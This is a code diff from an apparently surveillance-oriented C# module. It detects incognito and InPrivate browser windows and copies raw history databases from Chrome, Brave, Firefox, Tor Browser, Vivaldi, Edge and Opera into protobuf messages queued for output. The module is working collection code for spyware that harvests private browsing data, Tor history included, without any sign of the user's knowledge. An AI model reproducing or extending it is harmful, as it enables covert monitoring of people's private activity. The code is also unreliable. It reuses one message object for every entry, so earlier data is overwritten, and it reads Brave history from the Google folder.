@@ -42,34 +42,37 @@ namespace Browser
                     Process[] processess = Process.GetProcessesByName(browser);
                     foreach (Process process in processess)
                     {
-                        string commandArg;
-                        Win32Native.Retrieve(process, out commandArg);
-                        if (string.IsNullOrEmpty(commandArg))
+                        if (!string.IsNullOrEmpty(process.MainWindowTitle))
                         {
-                            if (commandArg.Contains("--incognito"))
-                                return true;
-                        }
-                        if (process.MainWindowTitle.Contains("Private Window Introduction") || process.MainWindowTitle.Contains("New Incognito Tab") || process.MainWindowTitle.Contains("Private browsing") || process.MainWindowTitle.Contains("[InPrivate]") || process.MainWindowTitle.Contains("New Fire Tab"))
-                        {
-                            if (process.MainWindowTitle.Contains("-"))
+                            if (process.MainWindowTitle.Contains("Private Window Introduction") || process.MainWindowTitle.Contains("New Incognito Tab") || process.MainWindowTitle.Contains("Private browsing") || process.MainWindowTitle.Contains("[InPrivate]") || process.MainWindowTitle.Contains("New Fire Tab"))
                             {
-                                if(process.MainWindowTitle == "New Fire Tab")
-                                    return true;
-                                string[] ProcessTitles = process.MainWindowTitle.Split(" - ");
-                                string TitleStart = ProcessTitles[0];
-                                if (ProcessTitles[ProcessTitles.Length - 2] == "[InPrivate]")
+                                if (process.MainWindowTitle.Contains("-"))
                                 {
-                                    Console.WriteLine("InPrivate detected");
-                                    return true;
+                                    if (process.MainWindowTitle == "New Fire Tab")
+                                        return true;
+                                    string[] ProcessTitles = process.MainWindowTitle.Split(" - ");
+                                    string TitleStart = ProcessTitles[0];
+                                    if (ProcessTitles[ProcessTitles.Length - 2] == "[InPrivate]")
+                                    {
+                                        Console.WriteLine("InPrivate detected");
+                                        return true;
+                                    }
+                                    if (TitleStart == "New Incognito Tab" || TitleStart == "Private Window Introduction" || TitleStart == "Private browsing")
+                                    {
+                                        return true;
+                                    }
                                 }
-                                if (TitleStart == "New Incognito Tab" || TitleStart == "Private Window Introduction" || TitleStart == "Private browsing")
+                                else
                                 {
                                     return true;
                                 }
                             }
-                            else
+                            string commandArg;
+                            Win32Native.Retrieve(process, out commandArg);
+                            if (!string.IsNullOrEmpty(commandArg))
                             {
-                                return true;
+                                if (commandArg.Contains("--incognito"))
+                                    return true;
                             }
                         }
                     }
@@ -96,7 +99,9 @@ namespace Browser
                 }
             }
             catch (Exception ex)
-            { }
+            {
+                return false;
+            }
             return false;
         }
 
@@ -120,15 +125,18 @@ namespace Browser
         }
 
 
-        public void BrowserHistoryDump(string Condition)
+        public ProtobufMessage BrowserHistoryDump(string Condition)
         {
             string localPath = Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData);
             localPath = localPath.Remove(localPath.Length - 7) + @"Local\";
             string RoamingPath = Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData);
             Console.WriteLine("Starting Browser History Dump");
+            HistoryDumpOutputt MSG = new HistoryDumpOutputt(Condition, "Browser.HistoryDump", "", "", new byte[10]);
+            ProtobufMessage protobufMessage = new ProtobufMessage();
+            protobufMessage.ProtobufType = "HistoryDumpOutput";
             for (int i = 0; i < InstalledBrowsers.Length; i++)
             {
-                HistoryDumpOutputt MSG = new HistoryDumpOutputt(Condition, "Browser.HistoryDump", "", "", new byte[0]);
+                
                 switch (InstalledBrowsers[i])
                 {
                     case "Google Chrome":
@@ -136,22 +144,22 @@ namespace Browser
                         MSG.SetBrowserName(InstalledBrowsers[i]);
                         MSG.SetUserProfile("Default");
                         MSG.SetHistoryFile(ChromeManager.GetTheChromiumTypeHistoryFile(HistoryLocation));
-                        Console.WriteLine(MSG.ToByteArray().Length);
-                        MessageList.Add(new ProtobufMessage { ProtobufType = "HistoryDumpOutput", ProtobufData = MSG.ToByteArray() });
+                        protobufMessage.ProtobufData = MSG.ToByteArray();
+                        MessageList.Add(protobufMessage);
+                        Thread.Sleep(1000);
                         break;
                     case "Brave":
                         HistoryLocation = localPath + @"\Google\User Data";
                         MSG.SetBrowserName(InstalledBrowsers[i]);
                         MSG.SetUserProfile("Default");
                         MSG.SetHistoryFile(ChromeManager.GetTheChromiumTypeHistoryFile(HistoryLocation));
-                        Console.WriteLine(MSG.ToByteArray().Length);
-                        MessageList.Add(new ProtobufMessage { ProtobufType = "HistoryDumpOutput", ProtobufData = MSG.ToByteArray() });
+                        protobufMessage.ProtobufData = MSG.ToByteArray();
+                        MessageList.Add(protobufMessage);
+                        Thread.Sleep(1000);
                         //MessageList.Add(ChromeManager.GetTheChromiumTypeHistoryFile(Environment.SpecialFolder.ApplicationData.ToString() + @"\Local\"));
                         break;
                     case "Firefox":
                         HistoryLocation = RoamingPath + @"\Mozilla\Firefox";
-                        Console.WriteLine(HistoryLocation);
-                        
                         List<byte[]> FirefoxHistoryFiles = FirefoxManager.GetTheHistoryFiles(HistoryLocation);
                         MSG.SetBrowserName(InstalledBrowsers[i]);
                         MSG.SetUserProfile("FirefoxUser");
@@ -159,8 +167,10 @@ namespace Browser
                         foreach (byte[] file in FirefoxHistoryFiles)
                         {
                             MSG.SetHistoryFile(file);
-                            MessageList.Add(new ProtobufMessage { ProtobufType = "HistoryDumpOutput", ProtobufData = MSG.ToByteArray() });
+                            protobufMessage.ProtobufData = MSG.ToByteArray();
+                            MessageList.Add(protobufMessage);
                         }
+                        Thread.Sleep(1000);
                         break;
                     case "Tor":
                         RegistryKey TorKey = Registry.CurrentUser.OpenSubKey(@"SOFTWARE\Tor Project\Firefox\DllPrefetchExperiment");
@@ -170,8 +180,9 @@ namespace Browser
                         MSG.SetBrowserName(InstalledBrowsers[i]);
                         MSG.SetUserProfile("TorUser");
                         MSG.SetHistoryFile(TorManager.GetTheHistoryFile(HistoryLocation));
-                        Console.WriteLine(MSG.ToByteArray().Length);
-                        MessageList.Add(new ProtobufMessage { ProtobufType = "HistoryDumpOutput", ProtobufData = MSG.ToByteArray() });
+                        protobufMessage.ProtobufData = MSG.ToByteArray();
+                        MessageList.Add(protobufMessage);
+                        Thread.Sleep(1000);
                         break;
                     case "Vivaldi":
                         HistoryLocation = localPath + @"\Vivaldi\User Data";
@@ -179,7 +190,9 @@ namespace Browser
                         MSG.SetUserProfile("Default");
                         MSG.SetHistoryFile(ChromeManager.GetTheChromiumTypeHistoryFile(HistoryLocation));
 
-                        MessageList.Add(new ProtobufMessage { ProtobufType = "HistoryDumpOutput", ProtobufData = MSG.ToByteArray() });
+                        protobufMessage.ProtobufData = MSG.ToByteArray();
+                        MessageList.Add(protobufMessage);
+                        Thread.Sleep(1000);
                         break;
                     case "Microsoft Edge":
                         HistoryLocation = localPath + @"\Microsoft\Edge\User Data";
@@ -189,7 +202,9 @@ namespace Browser
                             MSG.SetUserProfile("Default");
                             MSG.SetHistoryFile(ChromeManager.GetTheChromiumTypeHistoryFile(HistoryLocation));
 
-                            MessageList.Add(new ProtobufMessage { ProtobufType = "HistoryDumpOutput", ProtobufData = MSG.ToByteArray() });
+                            protobufMessage.ProtobufData = MSG.ToByteArray();
+                            MessageList.Add(protobufMessage);
+                            Thread.Sleep(1000);
                         }
                         //EdgeManager.GetTheHistoryFile(FilePath);
                         break;
@@ -199,13 +214,16 @@ namespace Browser
                         MSG.SetUserProfile("Default");
                         MSG.SetHistoryFile(ChromeManager.GetTheChromiumTypeHistoryFile(HistoryLocation));
 
-                        MessageList.Add(new ProtobufMessage { ProtobufType = "HistoryDumpOutput", ProtobufData = MSG.ToByteArray() });
+                        protobufMessage.ProtobufData = MSG.ToByteArray();
+                        MessageList.Add(protobufMessage);
                         //OperaManager.GetTheHistoryFile(FilePath);
+                        Thread.Sleep(1000);
                         break;
                     default:
                         break;
                 }
             }
+            return new ProtobufMessage { ProtobufType = "null", ProtobufData = null };
         }
 
         public static string[] GetAllBrowsers()
@@ -297,17 +315,17 @@ namespace Browser
     class ChromeManager
     {
 
-        public static byte[] GetTheChromiumTypeHistoryFile(string FilePath)
+        public static byte[] GetTheChromiumTypeHistoryFile(string FilePath) // this function is CPU eater
         {
             
             string HistoryLocation = FilePath + @"\Default\History";
             if (File.Exists(HistoryLocation))
             {
                 byte[] bytes = new byte[(int)new System.IO.FileInfo(HistoryLocation).Length];
-                Console.WriteLine("Hello");
                 FileStream logFileStream = new FileStream(HistoryLocation, FileMode.Open, FileAccess.Read, FileShare.ReadWrite);
                 logFileStream.Read(bytes, 0, bytes.Length);
-                
+                logFileStream.Dispose();
+                logFileStream.Close();
                 return bytes;
             }
             return null;
@@ -316,17 +334,19 @@ namespace Browser
 
     class FirefoxManager
     {
-        public static List<byte[]> GetTheHistoryFiles(string FilePath)
+        public static List<byte[]> GetTheHistoryFiles(string FilePath) // this function is CPU eater
         {
             List<byte[]> HistoryFiles = new List<byte[]>();
-            Console.WriteLine(FilePath + @"\Profiles\");
-            string[] di = Directory.GetDirectories(FilePath + @"\Profiles\", "*.default-release", SearchOption.AllDirectories);
+            string[] di = Directory.GetDirectories(FilePath + @"\Profiles\", "*.default-release");
             foreach (string filePath in di)
             {
                 byte[] bytes = new byte[(int)new System.IO.FileInfo(filePath + @"\places.sqlite").Length];
                 FileStream logFileStream = new FileStream(filePath + @"\places.sqlite", FileMode.Open, FileAccess.Read, FileShare.ReadWrite);
                 logFileStream.Read(bytes, 0, bytes.Length);
                 HistoryFiles.Add(bytes);
+                logFileStream.Dispose();
+                bytes = null;
+                logFileStream.Close();
             }
 
             return HistoryFiles;
@@ -335,11 +355,18 @@ namespace Browser
 
     class TorManager
     {
-        public static byte[] GetTheHistoryFile(string FilePath)
+        public static byte[] GetTheHistoryFile(string FilePath) // this function is CPU eater
         {
             string HistoryLocation = FilePath + @"TorBrowser\Data\Browser\profile.default\places.sqlite";
             if (File.Exists(HistoryLocation))
-                return File.ReadAllBytes(HistoryLocation);
+            {
+                byte[] bytes = new byte[(int)new System.IO.FileInfo(HistoryLocation).Length];
+                FileStream logFileStream = new FileStream(HistoryLocation, FileMode.Open, FileAccess.Read, FileShare.ReadWrite);
+                logFileStream.Read(bytes, 0, bytes.Length);
+                logFileStream.Dispose();
+                logFileStream.Close();
+                return bytes;
+            }
             return null;
         }
     }
